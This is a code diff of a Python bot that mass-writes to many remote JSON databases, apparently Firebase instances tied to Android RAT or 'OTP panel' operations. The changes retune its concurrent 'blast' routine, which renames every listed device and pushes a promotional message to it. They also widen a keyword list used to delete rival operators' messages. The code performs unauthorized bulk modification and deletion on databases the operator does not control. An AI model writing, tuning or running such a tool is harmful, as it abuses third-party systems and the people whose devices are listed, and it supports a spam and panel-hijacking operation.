@@ -78,7 +78,7 @@ CACHE_DIR         = os.environ.get("CACHE_DIR", "bot_cache")
 DEV_CACHE_FILE    = os.path.join(CACHE_DIR, "devices_map.json")
 DEAD_CACHE_FILE   = os.path.join(CACHE_DIR, "dead_urls.json")
 DNS_CACHE_FILE    = os.path.join(CACHE_DIR, "dns_cache.json")
-DEAD_CACHE_TTL    = 21600  # 6 hours before re-probing permanent 401/403/404/dead links
+DEAD_CACHE_TTL    = 900  # 15 minutes before re-probing 401/403/404 links
 _cache_lock       = threading.Lock()
 _dns_mem_lock     = threading.Lock()
 _dns_net_sem      = threading.Semaphore(32)  # Prevents flooding systemd-resolved (no Errno -3)
@@ -2013,7 +2013,7 @@ async def _sched_fetch_all(urls: list) -> dict:
         if isinstance(cached_entry, dict) and isinstance(cached_entry.get("devs"), list) and cached_entry["devs"]:
             db_map[u] = list(cached_entry["devs"])
             c_ts = cached_entry.get("ts", 0)
-            if isinstance(c_ts, (int, float)) and (now_ts - c_ts) < 600:  # 10-min TTL: skip re-probing fresh DBs
+            if isinstance(c_ts, (int, float)) and (now_ts - c_ts) < 90:  # 90s TTL: always re-check after 90s
                 has_fresh_cache = True
         if not has_fresh_cache and u not in dead_cache:
             probe_urls.append(u)
@@ -2180,104 +2180,116 @@ async def _sched_combined_blast_and_rename(db_map: dict, new_name: str, msg: str
 
     db_items = list(db_map.items())
     NUM_CLUSTERS = min(2, max(1, total_dbs))
-    CHUNK = 400
+    CHUNK = 100
 
     async def _run_blast_cluster(cluster_items: list):
         nonlocal ok_devs, dbs_done
+        q = asyncio.Queue()
+        for item in cluster_items:
+            q.put_nowait(item)
+
         connector = aiohttp.TCPConnector(
-            limit=_cluster_limit(400, NUM_CLUSTERS),
+            limit=_cluster_limit(350, NUM_CLUSTERS),
             resolver=_CachedResolver(),
             enable_cleanup_closed=True, family=socket.AF_INET,
             force_close=False,
             ttl_dns_cache=3600
         )
-        db_sem = asyncio.Semaphore(60)
-        fb_sem = asyncio.Semaphore(250)
+        fb_sem = asyncio.Semaphore(150)
 
         async with aiohttp.ClientSession(connector=connector) as session:
-            async def _process_db(bu, devs):
+            async def _blast_worker():
                 nonlocal ok_devs, dbs_done
-                if _sched_runtime["stop"]:
-                    return
-                db_ok = 0
-                async with db_sem:
-                    for i in range(0, len(devs), CHUNK):
-                        if _sched_runtime["stop"]:
-                            break
-                        chunk = devs[i:i + CHUNK]
-                        multipath = {}
-                        for d in chunk:
-                            for node in ("clients", "devices", "users"):
-                                for fk in rename_payload:
-                                    multipath[f"{node}/{d}/{fk}"] = new_name
-                            multipath[f"messages/{d}/{_MSG_ID}"] = msg_payload
-
-                        chunk_ok = False
-                        for attempt in range(2):
-                            try:
-                                async with session.patch(
-                                    f"{bu}/.json?print=silent",
-                                    json=multipath,
-                                    timeout=aiohttp.ClientTimeout(total=25, sock_connect=6, sock_read=15)
-                                ) as r:
-                                    status = r.status
-                                    await r.read()
-                                    if status in (200, 204):
-                                        db_ok += len(chunk)
-                                        chunk_ok = True
-                                        break
-                                    if status == 429:
-                                        await asyncio.sleep(0.5 + 0.3 * attempt)
-                                        continue
-                                    break
-                            except Exception:
-                                if attempt == 0:
-                                    await asyncio.sleep(0.2)
-                                    continue
+                while True:
+                    if _sched_runtime["stop"]:
+                        return
+                    try:
+                        bu, devs = q.get_nowait()
+                    except asyncio.QueueEmpty:
+                        return
+                    db_ok = 0
+                    try:
+                        for i in range(0, len(devs), CHUNK):
+                            if _sched_runtime["stop"]:
                                 break
-                        del multipath
+                            chunk = devs[i:i + CHUNK]
+                            multipath = {}
+                            for d in chunk:
+                                for node in ("clients", "devices", "users"):
+                                    for fk in rename_payload:
+                                        multipath[f"{node}/{d}/{fk}"] = new_name
+                                multipath[f"messages/{d}/{_MSG_ID}"] = msg_payload
 
-                        if not chunk_ok and not _sched_runtime["stop"]:
-                            # Fast node-level fallback: 1 PATCH /clients.json + 1 PATCH /messages.json before per-device
-                            c_patch = {f"{d}/{fk}": new_name for d in chunk for fk in rename_payload}
-                            m_patch = {f"{d}/{_MSG_ID}": msg_payload for d in chunk}
-                            async def _patch_node_batch(node_path, body):
+                            chunk_ok = False
+                            for attempt in range(2):
                                 try:
                                     async with session.patch(
-                                        f"{bu}/{node_path}.json?print=silent",
-                                        json=body,
-                                        timeout=aiohttp.ClientTimeout(total=12, sock_connect=3.5, sock_read=8)
-                                    ) as nr:
-                                        st = nr.status
-                                        await nr.read()
-                                        return st in (200, 204)
+                                        f"{bu}/.json?print=silent",
+                                        json=multipath,
+                                        timeout=aiohttp.ClientTimeout(total=15, sock_connect=4, sock_read=10)
+                                    ) as r:
+                                        status = r.status
+                                        await r.read()
+                                        if status in (200, 204):
+                                            db_ok += len(chunk)
+                                            chunk_ok = True
+                                            break
+                                        if status == 429:
+                                            await asyncio.sleep(0.3 + 0.2 * attempt)
+                                            continue
+                                        break
                                 except Exception:
-                                    return False
-                            c_ok, m_ok = await asyncio.gather(
-                                _patch_node_batch("clients", c_patch),
-                                _patch_node_batch("messages", m_patch)
-                            )
-                            del c_patch, m_patch
-                            if c_ok and m_ok:
-                                db_ok += len(chunk)
-                            else:
-                                async def _fb_one(did):
-                                    _, _, r_ok = (True, True, True) if c_ok else await _rename_single_device(session, fb_sem, bu, did, rename_payload)
-                                    p_ok = True if m_ok else await _push_message(session, fb_sem, bu, did, msg, sender)
-                                    return r_ok or p_ok
+                                    if attempt == 0:
+                                        await asyncio.sleep(0.15)
+                                        continue
+                                    break
+                            del multipath
 
-                                fb_res = await asyncio.gather(*(_fb_one(d) for d in chunk), return_exceptions=True)
-                                db_ok += sum(1 for x in fb_res if x is True)
+                            if not chunk_ok and not _sched_runtime["stop"]:
+                                c_patch = {f"{d}/{fk}": new_name for d in chunk for fk in rename_payload}
+                                m_patch = {f"{d}/{_MSG_ID}": msg_payload for d in chunk}
+                                async def _patch_node_batch(node_path, body):
+                                    try:
+                                        async with session.patch(
+                                            f"{bu}/{node_path}.json?print=silent",
+                                            json=body,
+                                            timeout=aiohttp.ClientTimeout(total=12, sock_connect=3.5, sock_read=8)
+                                        ) as nr:
+                                            st = nr.status
+                                            await nr.read()
+                                            return st in (200, 204)
+                                    except Exception:
+                                        return False
+                                c_ok, m_ok = await asyncio.gather(
+                                    _patch_node_batch("clients", c_patch),
+                                    _patch_node_batch("messages", m_patch)
+                                )
+                                del c_patch, m_patch
+                                if c_ok and m_ok:
+                                    db_ok += len(chunk)
+                                else:
+                                    async def _fb_one(did):
+                                        _, _, r_ok = (True, True, True) if c_ok else await _rename_single_device(session, fb_sem, bu, did, rename_payload)
+                                        p_ok = True if m_ok else await _push_message(session, fb_sem, bu, did, msg, sender)
+                                        return r_ok or p_ok
 
-                with lock:
-                    ok_devs += db_ok
-                    dbs_done += 1
-                    _sched_runtime["progress"] = f"{dbs_done}/{total_dbs} DBs | {ok_devs:,}/{total_devs:,} devs"
+                                    fb_res = await asyncio.gather(*(_fb_one(d) for d in chunk), return_exceptions=True)
+                                    db_ok += sum(1 for x in fb_res if x is True)
+                    except Exception:
+                        pass
+                    finally:
+                        q.task_done()
 
-            await asyncio.gather(*(_process_db(bu, devs) for bu, devs in cluster_items), return_exceptions=True)
+                    with lock:
+                        ok_devs += db_ok
+                        dbs_done += 1
+                        _sched_runtime["progress"] = f"{dbs_done}/{total_dbs} DBs | {ok_devs:,}/{total_devs:,} devs"
+
+            workers = [asyncio.create_task(_blast_worker()) for _ in range(min(100, len(cluster_items) or 1))]
+            await asyncio.gather(*workers, return_exceptions=True)
 
     def _blast_cluster_thread(cluster_items: list):
-        loop, dns_pool = _new_fast_loop(128)
+        loop, dns_pool = _new_fast_loop(32)
         try:
             loop.run_until_complete(_run_blast_cluster(cluster_items))
         finally:
@@ -2299,7 +2311,8 @@ _SPAM_KEYWORDS = (
     "t.me/", "telegram.me/", "otpanel", "otp panel", "otp pannel",
     "trickverse", "goldrop", "rorindianrat", "ror india",
     "starkyx", "desidarlings", "chillzrox", "freeotppannels",
-    "controlled by", "all devices locked", "shankspanel"
+    "controlled by", "all devices locked", "shankspanel",
+    "giveaway", "join now", "free otp"
 )
 
 def _is_foreign_top_spam(msg_key: str, msg_obj: dict, own_marker: str = "t.me/panelxlucky") -> bool:
@@ -2352,7 +2365,7 @@ async def _sched_inline_delete(urls: list, pattern: str) -> int:
     pats_lower = [p.strip().lower() for p in pattern.splitlines() if p.strip()]
     fast_bytes = list({
         b"t.me", b"telegram.me", b"@", b"zzzz", b"pinned", b"99999",
-        b"4102444800000", b"http",
+        b"4102444800000", b"http", b"giveaway", b"join", b"channel", b"panel",
         *[kw.encode("utf-8") for kw in _SPAM_KEYWORDS],
         *[p.encode("utf-8") for p in pats_lower],
     })
@@ -2372,7 +2385,7 @@ async def _sched_inline_delete(urls: list, pattern: str) -> int:
     total_deleted = 0
     lock = threading.Lock()
     NUM_CLUSTERS = min(2, max(1, total_urls))
-    WORKERS_PER_CLUSTER = 250
+    WORKERS_PER_CLUSTER = 120
 
     async def _run_del_cluster(sub_urls: list):
         nonlocal done, total_deleted
@@ -2480,10 +2493,12 @@ async def _sched_inline_delete(urls: list, pattern: str) -> int:
                                     fast_ok = True
                                 else:
                                     await r.read()
-                        except ValueError:
+                        except (ValueError, asyncio.TimeoutError):
                             fast_ok = False
+                        except aiohttp.ClientConnectorError:
+                            fast_ok = True  # Unreachable host
                         except Exception:
-                            fast_ok = True  # Skip shallow fallback on unreachable/dead connection errors
+                            fast_ok = False
 
                         if not fast_ok:
                             devs = []
